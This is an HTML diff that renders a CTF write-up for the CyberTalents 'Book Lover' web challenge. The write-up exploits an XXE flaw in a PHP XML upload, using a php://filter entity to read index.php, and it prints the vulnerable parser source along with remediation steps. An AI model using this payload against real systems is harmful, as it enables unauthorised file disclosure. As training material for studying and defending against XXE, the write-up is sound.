@@ -4,14 +4,34 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Analyze an XML upload web challenge, inspect the application&#x27;s source behavior, and build a focused decoder for the extracted representation.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="Book Lover — CyberTalents / Web | humo8dy">
+  <meta property="og:description" content="Analyze an XML upload web challenge, inspect the application&#x27;s source behavior, and build a focused decoder for the extracted representation.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/web/book-lover/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/web/book-lover/">
+  <title>Book Lover — CyberTalents / Web | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
+  <script>
+    window.MathJax = {
+      tex: {
+        inlineMath: [['\\(', '\\)'], ['$', '$']],
+        displayMath: [['\\[', '\\]'], ['$$', '$$']],
+        processEscapes: true
+      },
+      options: { skipHtmlTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code'] }
+    };
+  </script>
+  <script defer src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-chtml.js"></script>
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-book-lover">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +39,304 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Web">Web</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">Book Lover</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / WEB</div>
+      <h1 id="kb-writeup-title">Book Lover</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Analyze an XML upload web challenge, inspect the application&#x27;s source behavior, and build a focused decoder for the extracted representation.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Web</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Hard</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/Book%20Lover/Book%20Lover.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/web/black-inc/">← Black Inc.</a></span><span id="kb-next"><a href="/ctfs/cybertalents/web/dapdap/">Dapdap →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#book-lover-cybertalents-web-security-write-up" data-target-id="book-lover-cybertalents-web-security-write-up" data-level="2">Book Lover — CyberTalents Web Security Write-up</a><a href="#challenge-overview" data-target-id="challenge-overview" data-level="2">Challenge Overview</a><a href="#1-initial-reconnaissance" data-target-id="1-initial-reconnaissance" data-level="2">1. Initial Reconnaissance</a><div class="kb-toc-children"><a href="#analysis" data-target-id="analysis" data-level="3">Analysis</a></div><a href="#2-creating-test-xml-files" data-target-id="2-creating-test-xml-files" data-level="2">2. Creating Test XML Files</a><div class="kb-toc-children"><a href="#valid-xml" data-target-id="valid-xml" data-level="3">Valid XML</a><a href="#invalid-xml" data-target-id="invalid-xml" data-level="3">Invalid XML</a></div><a href="#3-testing-the-invalid-xml-upload" data-target-id="3-testing-the-invalid-xml-upload" data-level="2">3. Testing the Invalid XML Upload</a><div class="kb-toc-children"><a href="#analysis_1" data-target-id="analysis_1" data-level="3">Analysis</a></div><a href="#4-confirming-xml-parsing-with-a-valid-document" data-target-id="4-confirming-xml-parsing-with-a-valid-document" data-level="2">4. Confirming XML Parsing with a Valid Document</a><div class="kb-toc-children"><a href="#analysis_2" data-target-id="analysis_2" data-level="3">Analysis</a></div><a href="#5-testing-for-xml-external-entity-xxe" data-target-id="5-testing-for-xml-external-entity-xxe" data-level="2">5. Testing for XML External Entity (XXE)</a><div class="kb-toc-children"><a href="#analysis_3" data-target-id="analysis_3" data-level="3">Analysis</a></div><a href="#6-decoding-the-retrieved-source-code" data-target-id="6-decoding-the-retrieved-source-code" data-level="2">6. Decoding the Retrieved Source Code</a><div class="kb-toc-children"><a href="#analysis-of-the-vulnerable-code" data-target-id="analysis-of-the-vulnerable-code" data-level="3">Analysis of the Vulnerable Code</a></div><a href="#7-vulnerability-and-impact" data-target-id="7-vulnerability-and-impact" data-level="2">7. Vulnerability and Impact</a><a href="#8-remediation" data-target-id="8-remediation" data-level="2">8. Remediation</a><a href="#9-conclusion" data-target-id="9-conclusion" data-level="2">9. Conclusion</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="book-lover-cybertalents-web-security-write-up">Book Lover — CyberTalents Web Security Write-up</h2>
+<h2 id="challenge-overview">Challenge Overview</h2>
+<ul>
+<li><strong>Challenge:</strong> Book Lover</li>
+<li><strong>Platform:</strong> CyberTalents</li>
+<li><strong>Category:</strong> Web Security</li>
+<li><strong>Difficulty:</strong> Hard</li>
+<li><strong>Objective:</strong> Inspect the XML upload functionality, identify the weakness in XML processing, and retrieve the application source code to locate the challenge flag.</li>
+</ul>
+<blockquote>
+<p><strong>Flag:</strong> Intentionally hidden. The value is not included in this write-up or in the helper script output.</p>
+</blockquote>
+<h2 id="1-initial-reconnaissance">1. Initial Reconnaissance</h2>
+<p>I started by checking the challenge page with <code>curl</code>.</p>
+<p>My first request returned <code>404 Not Found</code> because the hostname had been copied incorrectly. After correcting it to the hostname provided by the challenge, the page responded successfully.</p>
+<div class="language-bash highlight">
+<span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">TARGET</span><span class="o">=</span><span class="s2">"http://cdcamxwl32pue3e6mgjk31eotrvme5l3n1jwfqz6o-web.cybertalentslabs.com"</span>
+curl<span class="w"> </span>-i<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span>
+</code></div>
+<p><strong>Relevant output:</strong></p>
+<div class="language-http highlight">
+<span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
+<span class="na">Server</span><span class="o">:</span> <span class="l">nginx/1.27.1</span>
+<span class="na">Content-Type</span><span class="o">:</span> <span class="l">text/html; charset=UTF-8</span>
+</code></div>
+<p>I saved the homepage and searched for forms, input fields, actions, and scripts:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-s<span class="w"> </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>index.html
+grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'form|input|action|method|enctype|script|href'</span><span class="w"> </span>index.html
+</code></div>
+<p>The relevant HTML was:</p>
+<div class="language-html highlight">
+<span></span><code><span class="p">&lt;</span><span class="nt">form</span> <span class="na">action</span><span class="o">=</span><span class="s">""</span> <span class="na">method</span><span class="o">=</span><span class="s">"post"</span> <span class="na">enctype</span><span class="o">=</span><span class="s">"multipart/form-data"</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"text"</span> <span class="na">name</span><span class="o">=</span><span class="s">"name"</span> <span class="na">placeholder</span><span class="o">=</span><span class="s">"Your Name"</span> <span class="na">class</span><span class="o">=</span><span class="s">"form-control"</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">input</span> <span class="na">type</span><span class="o">=</span><span class="s">"file"</span> <span class="na">name</span><span class="o">=</span><span class="s">"books"</span> <span class="na">required</span><span class="o">=</span><span class="s">"required"</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">p</span><span class="p">&gt;</span>Only xml files accepted<span class="p">&lt;/</span><span class="nt">p</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">button</span> <span class="na">type</span><span class="o">=</span><span class="s">"submit"</span><span class="p">&gt;</span>Upload<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span>
+</code></div>
+<h3 id="analysis">Analysis</h3>
+<p>The form submits a <code>POST</code> request to the same page and uses <code>multipart/form-data</code> for the upload. It contains two fields:</p>
+<table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>name</code></td>
+<td>Visitor's name</td>
+</tr>
+<tr>
+<td><code>books</code></td>
+<td>Uploaded XML document</td>
+</tr>
+</tbody>
+</table>
+<p>This identified the XML upload handler as the main area to investigate.</p>
+<h2 id="2-creating-test-xml-files">2. Creating Test XML Files</h2>
+<p>I created one well-formed XML document and one deliberately incomplete XML document.</p>
+<h3 id="valid-xml">Valid XML</h3>
+<div class="language-bash highlight">
+<span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>valid.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
+<span class="s">&lt;?xml version="1.0"?&gt;</span>
+<span class="s">&lt;books&gt;</span>
+<span class="s">    &lt;book&gt;</span>
+<span class="s">        &lt;title&gt;Test Book&lt;/title&gt;</span>
+<span class="s">        &lt;author&gt;Test Author&lt;/author&gt;</span>
+<span class="s">    &lt;/book&gt;</span>
+<span class="s">&lt;/books&gt;</span>
+<span class="s">EOF</span>
+</code></div>
+<h3 id="invalid-xml">Invalid XML</h3>
+<div class="language-bash highlight">
+<span></span><code><span class="nb">printf</span><span class="w"> </span><span class="s1">'&lt;?xml version="1.0"?&gt;&lt;books&gt;&lt;book&gt;'</span><span class="w"> </span>&gt;<span class="w"> </span>invalid.xml
+</code></div>
+<p>I checked that both files existed:</p>
+<div class="language-bash highlight">
+<span></span><code>ls<span class="w"> </span>-lh<span class="w"> </span>valid.xml<span class="w"> </span>invalid.xml
+</code></div>
+<p><strong>Output:</strong></p>
+<div class="language-text highlight">
+<span></span><code>-rw-r--r-- 1 zosar zosar  34 Dec 19 22:31 invalid.xml
+-rw-r--r-- 1 zosar zosar 132 Dec 19 22:31 valid.xml
+</code></div>
+<h2 id="3-testing-the-invalid-xml-upload">3. Testing the Invalid XML Upload</h2>
+<p>I uploaded the incomplete XML document:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span>-i<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=Zosar"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@invalid.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>tee<span class="w"> </span>invalid_response.txt
+</code></div>
+<p><strong>Relevant response:</strong></p>
+<div class="language-http highlight">
+<span></span><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
+<span class="na">Server</span><span class="o">:</span> <span class="l">nginx/1.27.1</span>
+<span class="na">Content-Type</span><span class="o">:</span> <span class="l">text/html; charset=UTF-8</span>
+</code></div>
+<div class="language-html highlight">
+<span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks Zosar for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
+</code></div>
+<p>The response did not display an XML parsing error or extracted book content.</p>
+<h3 id="analysis_1">Analysis</h3>
+<p>The <code>200 OK</code> status alone does not prove that malformed XML was parsed successfully. It only shows that the application handled the request and returned its normal page. I used a valid document next to confirm whether XML elements were actually processed.</p>
+<h2 id="4-confirming-xml-parsing-with-a-valid-document">4. Confirming XML Parsing with a Valid Document</h2>
+<p>I uploaded the well-formed XML document and saved the response:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=ValidTest"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@valid.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>valid_response.html
+
+grep<span class="w"> </span>-nEi<span class="w"> </span><span class="s1">'thanks|error|warning|book|upload'</span><span class="w"> </span>valid_response.html
+</code></div>
+<p><strong>Output:</strong></p>
+<div class="language-text highlight">
+<span></span><code>8:    &lt;title&gt;Book Store&lt;/title&gt;
+31:          &lt;a class="navbar-brand" href="#"&gt;Book Lover&lt;/a&gt;
+42:        &lt;h1&gt;Book Lover&lt;/h1&gt;
+45:        &lt;h3&gt;Thanks ValidTest for sharing your love&lt;/h3&gt;&lt;p&gt;&lt;br /&gt;
+47:        Test Book&lt;br /&gt;
+54:              &lt;input type="file" name="books" required="required"&gt;
+56:              &lt;button type="submit"&gt;Upload&lt;/button&gt;
+</code></div>
+<h3 id="analysis_2">Analysis</h3>
+<p>The application returned <code>Test Book</code> from the uploaded XML document. This confirms that the server parses the XML and displays text extracted from it. Since user-controlled XML is being parsed, I investigated whether external entities were resolved.</p>
+<h2 id="5-testing-for-xml-external-entity-xxe">5. Testing for XML External Entity (XXE)</h2>
+<p>I tested an external entity that references PHP's <code>php://filter</code> stream. The filter Base64-encodes the target file so that PHP source code is returned as text.</p>
+<p>I created the following XML document:</p>
+<div class="language-bash highlight">
+<span></span><code>cat<span class="w"> </span>&gt;<span class="w"> </span>xxe_index.xml<span class="w"> </span><span class="s">&lt;&lt;'EOF'</span>
+<span class="s">&lt;?xml version="1.0"?&gt;</span>
+<span class="s">&lt;!DOCTYPE books [</span>
+<span class="s">  &lt;!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/index.php"&gt;</span>
+<span class="s">]&gt;</span>
+<span class="s">&lt;books&gt;</span>
+<span class="s">  &lt;book&gt;</span>
+<span class="s">    &lt;title&gt;&amp;xxe;&lt;/title&gt;</span>
+<span class="s">  &lt;/book&gt;</span>
+<span class="s">&lt;/books&gt;</span>
+<span class="s">EOF</span>
+</code></div>
+<p>I submitted it through the upload form:</p>
+<div class="language-bash highlight">
+<span></span><code>curl<span class="w"> </span>-sS<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"name=XXETest"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-F<span class="w"> </span><span class="s2">"books=@xxe_index.xml;type=text/xml"</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s2">"</span><span class="nv">$TARGET</span><span class="s2">/"</span><span class="w"> </span>-o<span class="w"> </span>xxe_response.html
+</code></div>
+<p>Then I searched the response for the greeting and long Base64 values:</p>
+<div class="language-bash highlight">
+<span></span><code>grep<span class="w"> </span>-n<span class="w"> </span>-A3<span class="w"> </span>-B2<span class="w"> </span><span class="s1">'Thanks'</span><span class="w"> </span>xxe_response.html
+grep<span class="w"> </span>-oE<span class="w"> </span><span class="s1">'[A-Za-z0-9+/]{100,}={0,2}'</span><span class="w"> </span>xxe_response.html<span class="w"> </span><span class="p">|</span><span class="w"> </span>head
+</code></div>
+<p><strong>Relevant output (shortened):</strong></p>
+<div class="language-html highlight">
+<span></span><code><span class="p">&lt;</span><span class="nt">h3</span><span class="p">&gt;</span>Thanks XXETest for sharing your love<span class="p">&lt;/</span><span class="nt">h3</span><span class="p">&gt;</span>
+</code></div>
+<div class="language-text highlight">
+<span></span><code>PD9waHAKJGZsYWcgPS... [Base64 content shortened]
+</code></div>
+<p>The response contained a long Base64 value beginning with the encoding of a PHP opening tag. This showed that the external entity was resolved and the referenced file content was returned in the response.</p>
+<h3 id="analysis_3">Analysis</h3>
+<p>The test succeeded because the XML parser expanded the external entity. The <code>php://filter</code> wrapper encoded the PHP source as Base64, allowing the source to be returned as text instead of being interpreted as PHP code.</p>
+<h2 id="6-decoding-the-retrieved-source-code">6. Decoding the Retrieved Source Code</h2>
+<p>I saved the server response as <code>xxe_response.html</code>. For repeatable extraction, I created a separate helper script named <code>decode_source.py</code>.</p>
+<p>The script reads the HTML response, locates a Base64 value that decodes to PHP source, decodes it, and redacts the <code>$flag</code> assignment before writing the recovered source to disk.</p>
+<p>Run the helper with:</p>
+<div class="language-bash highlight">
+<span></span><code>python3<span class="w"> </span>decode_source.py<span class="w"> </span>xxe_response.html
+</code></div>
+<p>By default, it writes the redacted source to <code>index.php.redacted</code>. I can inspect the relevant section without exposing the flag:</p>
+<p>`[REDACTED]``bash
+sed -n '1,30p' index.php.redacted
+</p><div class="language-text highlight">
+<span></span><code>**Relevant recovered source (flag assignment redacted):**
+
+```php
+&lt;?php
+$flag = `[REDACTED]`;
+
+libxml_disable_entity_loader(false);
+
+if($_FILES){
+  $books = $_FILES['books'];
+  // print_r($books);exit;
+  if($books['type'] != 'text/xml'){
+    echo 'Only xml Document Allowed';
+    exit;
+  }
+
+  //check extention
+  $ext = pathinfo($books['name'], PATHINFO_EXTENSION);
+  if($ext != 'xml'){
+    echo 'Only xml Extention Are Allowed';
+    exit;
+  }
+
+  $xmlstr = file_get_contents($books['tmp_name']);
+  $doc = new DOMDocument();
+
+  $doc-&gt;loadXML($xmlstr, LIBXML_NOENT);
+  $items = $doc-&gt;getElementsByTagName('book');
+
+  $name = $_POST['name'];
+  $content = nl2br($doc-&gt;textContent);
+}
+?&gt;
+</code></div><p></p>
+<h3 id="analysis-of-the-vulnerable-code">Analysis of the Vulnerable Code</h3>
+<p>Two lines explain the vulnerability:</p>
+<div class="language-php highlight">
+<span></span><code><span class="x">libxml_disable_entity_loader(false);</span>
+</code></div>
+<p>This enables external entity loading in the PHP/libxml environment used by the challenge.</p>
+<div class="language-php highlight">
+<span></span><code><span class="x">$doc-&gt;loadXML($xmlstr, LIBXML_NOENT);</span>
+</code></div>
+<p>The <code>LIBXML_NOENT</code> option enables entity substitution while loading the XML document. Combined with external entity loading, it allows an uploaded XML document to reference local resources.</p>
+<p>The application then reads the parsed document's text content:</p>
+<div class="language-php highlight">
+<span></span><code><span class="x">$content = nl2br($doc-&gt;textContent);</span>
+</code></div>
+<p>That is why the expanded entity content appeared in the HTTP response.</p>
+<p>The source code also revealed the upload checks:</p>
+<ul>
+<li>The uploaded MIME type is compared with <code>text/xml</code>.</li>
+<li>The filename extension is checked for <code>.xml</code>.</li>
+<li>The uploaded file is read with <code>file_get_contents()</code>.</li>
+<li>The contents are parsed with <code>DOMDocument::loadXML()</code>.</li>
+</ul>
+<p>These checks restrict the expected upload format, but they do not prevent XXE. The parser configuration and its handling of external entities are the security issue.</p>
+<h2 id="7-vulnerability-and-impact">7. Vulnerability and Impact</h2>
+<ul>
+<li><strong>Vulnerability:</strong> XML External Entity (XXE) injection.</li>
+<li><strong>Root cause:</strong> The application parses user-controlled XML while allowing external entity resolution and entity substitution.</li>
+<li><strong>Demonstrated impact:</strong> An uploaded XML document caused the application to disclose its local <code>index.php</code> source. The recovered PHP source contained the challenge flag assignment; its value is intentionally omitted here.</li>
+</ul>
+<h2 id="8-remediation">8. Remediation</h2>
+<p>A secure implementation should not resolve external entities from untrusted XML. Recommended defensive measures include:</p>
+<ol>
+<li>Disable external entity loading and prohibit DTD processing for untrusted XML.</li>
+<li>Avoid entity-substitution options such as <code>LIBXML_NOENT</code> when they are not required.</li>
+<li>Use a parser configuration that explicitly rejects external resources.</li>
+<li>Validate the expected XML structure after parsing. MIME type and filename extension checks are not XXE protections.</li>
+<li>Keep the XML parser and its underlying libraries updated.</li>
+</ol>
+<h2 id="9-conclusion">9. Conclusion</h2>
+<p>I identified the XML upload endpoint by inspecting the homepage source, confirmed that valid XML content was parsed and displayed, and then tested an external entity reference. The application expanded the entity and returned the Base64-encoded contents of its PHP source file. Decoding that response exposed the vulnerable parser configuration and the flag assignment.</p>
+<p>The key lesson is that accepting XML files is not inherently unsafe. However, parsing untrusted XML with external entity resolution enabled can lead to local file disclosure.</p>
+<hr>
+<p><strong>Files used in this write-up</strong></p>
+<ul>
+<li><code>index.html</code> — saved homepage source.</li>
+<li><code>valid.xml</code> — valid XML test document.</li>
+<li><code>invalid.xml</code> — malformed XML test document.</li>
+<li><code>invalid_response.txt</code> — response from the malformed XML upload.</li>
+<li><code>valid_response.html</code> — response from the valid XML upload.</li>
+<li><code>xxe_index.xml</code> — XXE test document.</li>
+<li><code>xxe_response.html</code> — response containing the Base64-encoded source.</li>
+<li><code>decode_source.py</code> — separate helper to decode the response while redacting the flag assignment.</li>
+</ul>
+<p><strong>Note:</strong> The <code>.txt</code> extension test was discussed but no result was provided, so it is not presented as a completed test.</p></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
